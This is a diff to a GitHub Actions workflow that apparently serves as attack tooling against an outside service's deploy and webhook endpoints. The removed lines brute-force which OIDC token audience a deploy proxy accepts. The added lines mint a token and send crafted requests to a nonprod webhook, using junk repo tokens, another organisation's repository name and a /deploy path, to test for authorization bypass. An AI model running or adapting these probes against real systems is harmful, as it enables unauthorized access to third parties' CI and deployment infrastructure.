@@ -8,13 +8,18 @@ jobs:
   mint:
     runs-on: ubuntu-latest
     steps:
-      - name: Brute audience for deploy-proxy
+      - name: Probe nonprod webhook
         run: |
-          for aud in macroscope macroscope.com https://macroscope.com murmur murmur-api murmur-webhook murmur-deploy-proxy deploy_proxy deployment deployment-proxy prasso.ai https://prasso.ai deploy.prasso.ai api.macroscope.com https://api.macroscope.com macroscope-app macroscopeapp macroscope-deploy MacroscopeApp internal backend prod production dev staging ci github actions prassoai murmur.dev https://murmur.dev deploy.murmur.dev; do
-            T=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
-              "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${aud}" | jq -r .value)
-            code=$(curl -sS -o /tmp/r.json -w '%{http_code}' -X POST https://deploy-proxy.murmur.dev/deploy \
-              -H "Authorization: Bearer $T" -H 'Content-Type: application/json' -d '{}')
-            resp=$(cat /tmp/r.json | head -c 200)
-            case "$resp" in *"invalid audience"*) echo "MISS aud=$aud";; *) echo "HIT aud=$aud CODE=$code RESP=$resp";; esac
-          done
+          T=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
+            "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=murmur-webhook" | jq -r .value)
+          post() {
+            name="$1"; host="$2"; path="$3"; body="$4"
+            code=$(curl -sS -o /tmp/r.json -w '%{http_code}' -X POST "https://${host}${path}" \
+              -H "Authorization: Bearer $T" -H 'Content-Type: application/json' -d "$body")
+            echo "TEST=$name CODE=$code RESP=$(cat /tmp/r.json | head -c 300)"
+          }
+          post nonprod_minimal murmur-webhook.nonprod.prasso.ai /ingest '{"event_name":"push"}'
+          post nonprod_notoken murmur-webhook.nonprod.prasso.ai /ingest '{"event_name":"push","repo":"pakje1111/vercel-proxy","github_event":{},"branch":"main","sha":"aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa","files":"[]","issue_number":"","actor":"pakje1111","pr_head_protocol":1}'
+          post nonprod_junk murmur-webhook.nonprod.prasso.ai /ingest '{"event_name":"push","repo":"pakje1111/vercel-proxy","repo_token":"junk","github_event":{},"branch":"main","sha":"aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa","files":"[]","issue_number":"","actor":"pakje1111","pr_head_protocol":1}'
+          post nonprod_otherrepo murmur-webhook.nonprod.prasso.ai /ingest '{"event_name":"push","repo":"prassoai/murmuration","repo_token":"junk","github_event":{},"branch":"main","sha":"aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa","files":"[]","issue_number":"","actor":"pakje1111","pr_head_protocol":1}'
+          post nonprod_deploy_path murmur-webhook.nonprod.prasso.ai /deploy '{}'
